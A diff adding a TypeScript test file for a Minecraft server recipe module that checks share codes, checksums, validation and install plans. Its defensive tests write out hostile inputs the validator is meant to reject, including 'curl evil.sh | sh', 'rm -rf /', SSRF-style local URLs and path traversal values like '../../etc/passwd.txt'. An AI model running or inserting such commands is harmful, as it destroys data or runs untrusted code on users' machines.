@@ -1,0 +1,152 @@
+import { expect, test } from 'bun:test';
+import { createHash } from 'node:crypto';
+import { readdirSync, readFileSync } from 'node:fs';
+import { join } from 'node:path';
+import {
+  BASE_EGGS,
+  buildInstallPlan,
+  decodeShareCode,
+  encodeShareCode,
+  exportRecipeJson,
+  importRecipeJson,
+  parseRecipe,
+  recipeContentHash,
+  verifyArtifactBytes,
+  type MicaRecipe,
+} from './egg-recipe';
+
+const sha = (text: string) => createHash('sha256').update(text).digest('hex');
+
+function sampleRecipe(): MicaRecipe {
+  return parseRecipe({
+    schema: 'mica-recipe/1',
+    name: 'SMP sinh tồn nhóm bạn',
+    description: 'Paper + LuckPerms + Dynmap, cấu hình sẵn cho nhóm 10 người.',
+    baseEggId: 'minecraft-paper',
+    runtimeVersion: '26.3',
+    tags: ['SMP', 'sinh tồn', 'plugin'],
+    artifacts: [
+      {
+        kind: 'plugin', name: 'LuckPerms',
+        source: { type: 'modrinth', projectId: 'luckperms', versionId: '5.4.141' },
+        fileName: 'LuckPerms-Bukkit-5.4.141.jar', sha256: sha('luckperms-jar'),
+      },
+      {
+        kind: 'plugin', name: 'Dynmap',
+        source: { type: 'hangar', projectId: 'dynmap', versionId: '3.7' },
+        fileName: 'Dynmap-3.7.jar', sha256: sha('dynmap-jar'),
+      },
+      {
+        kind: 'datapack', name: 'Terralith',
+        source: { type: 'url', url: 'https://cdn.example.com/terralith.zip' },
+        fileName: 'terralith.zip', sha256: sha('terralith-zip'),
+      },
+    ],
+    configOverrides: { 'server.properties': { motd: 'Server nhóm mình', 'max-players': '20' } },
+    variables: { MINECRAFT_VERSION: '26.3' },
+  });
+}
+
+test('base egg allowlist matches eggs/*.mica.json in repo', () => {
+  const dir = join(import.meta.dir, '..', 'eggs');
+  const ids = readdirSync(dir)
+    .filter((file) => file.endsWith('.mica.json'))
+    .map((file) => (JSON.parse(readFileSync(join(dir, file), 'utf8')) as { id: string }).id)
+    .sort();
+  expect(BASE_EGGS.map((egg) => egg.id as string).sort()).toEqual(ids);
+});
+
+test('share code round-trips and is compact', () => {
+  const recipe = sampleRecipe();
+  const code = encodeShareCode(recipe);
+  expect(code.startsWith('MICA1.')).toBe(true);
+  expect(code.length).toBeLessThan(1500);
+  expect(decodeShareCode(code)).toEqual(recipe);
+  // Dán mã có khoảng trắng/xuống dòng vẫn đọc được.
+  expect(decodeShareCode(`  ${code.slice(0, 20)}\n${code.slice(20)} `)).toEqual(recipe);
+});
+
+test('JSON export/import round-trips; content hash is stable', () => {
+  const recipe = sampleRecipe();
+  const json = exportRecipeJson(recipe);
+  expect(importRecipeJson(json)).toEqual(recipe);
+  expect(recipeContentHash(importRecipeJson(json))).toBe(recipeContentHash(recipe));
+  expect(() => importRecipeJson('không phải json')).toThrow('invalid recipe');
+});
+
+test('tampered share code is rejected by checksum', () => {
+  const code = encodeShareCode(sampleRecipe());
+  const [prefix, payload, checksum] = code.split('.');
+  const flipped = payload.slice(0, -2) + (payload.endsWith('A') ? 'B' : 'A') + payload.slice(-1);
+  expect(() => decodeShareCode(`${prefix}.${flipped}.${checksum}`)).toThrow();
+  expect(() => decodeShareCode(`${prefix}.${payload}.00000000`)).toThrow('checksum');
+  expect(() => decodeShareCode('MICA1.không-hợp-lệ')).toThrow('invalid share code');
+  expect(() => decodeShareCode('hello')).toThrow('invalid share code');
+});
+
+test('recipes can never carry scripts, startup or images', () => {
+  const base = sampleRecipe() as unknown as Record<string, unknown>;
+  for (const evil of [
+    { ...base, installScript: 'curl evil.sh | sh' },
+    { ...base, startup: 'java -jar evil.jar' },
+    { ...base, dockerImages: { x: 'evil/image' } },
+    { ...base, artifacts: [{ ...(base.artifacts as object[])[0], script: 'rm -rf /' }] },
+    { ...base, configOverrides: { 'x.yml': { nested: { command: 'op me' } } } },
+  ]) {
+    expect(() => parseRecipe(evil)).toThrow('forbidden field');
+  }
+});
+
+test('validation rejects unknown base egg, bad hash, unsafe URL and paths', () => {
+  const base = sampleRecipe() as unknown as Record<string, any>;
+  expect(() => parseRecipe({ ...base, baseEggId: 'egg-tu-che' })).toThrow('unknown base egg');
+  const badHash = structuredClone(base);
+  badHash.artifacts[0].sha256 = 'xyz';
+  expect(() => parseRecipe(badHash)).toThrow('sha256');
+  for (const url of [
+    'http://cdn.example.com/a.jar',
+    'https://127.0.0.1/a.jar',
+    'https://192.168.1.10/a.jar',
+    'https://localhost/a.jar',
+    'https://user:pass@cdn.example.com/a.jar',
+  ]) {
+    const evil = structuredClone(base);
+    evil.artifacts[2].source.url = url;
+    expect(() => parseRecipe(evil)).toThrow('url');
+  }
+  const traversal = structuredClone(base);
+  traversal.artifacts[0].fileName = '../evil.jar';
+  expect(() => parseRecipe(traversal)).toThrow('fileName');
+  const badConfig = structuredClone(base);
+  badConfig.configOverrides = { '../../etc/passwd.txt': { x: 'y' } };
+  expect(() => parseRecipe(badConfig)).toThrow('config path');
+  const dup = structuredClone(base);
+  dup.artifacts[1].fileName = dup.artifacts[0].fileName;
+  expect(() => parseRecipe(dup)).toThrow('duplicate');
+});
+
+test('tags are normalized (Vietnamese diacritics stripped)', () => {
+  expect(sampleRecipe().tags).toEqual(['smp', 'sinh-ton', 'plugin']);
+});
+
+test('hash verification accepts exact bytes and rejects mismatch', () => {
+  const recipe = sampleRecipe();
+  const artifact = recipe.artifacts[0];
+  expect(verifyArtifactBytes(artifact, new TextEncoder().encode('luckperms-jar'))).toBe(true);
+  expect(verifyArtifactBytes(artifact, new TextEncoder().encode('luckperms-jar-bi-doi'))).toBe(false);
+  expect(verifyArtifactBytes(artifact, new Uint8Array(0))).toBe(false);
+});
+
+test('install plan only runs the allowlisted base egg script', () => {
+  const plan = buildInstallPlan(sampleRecipe());
+  expect(plan[0].type).toBe('base-egg-install');
+  expect(plan.filter((step) => step.type === 'base-egg-install')).toHaveLength(1);
+  const downloads = plan.filter((step) => step.type === 'download-artifact');
+  expect(downloads.map((step) => step.targetPath)).toEqual([
+    'plugins/LuckPerms-Bukkit-5.4.141.jar',
+    'plugins/Dynmap-3.7.jar',
+    'world/datapacks/terralith.zip',
+  ]);
+  expect(plan.some((step) => step.type === 'write-config')).toBe(true);
+  expect(plan.some((step) => step.type === 'set-variable')).toBe(true);
+});
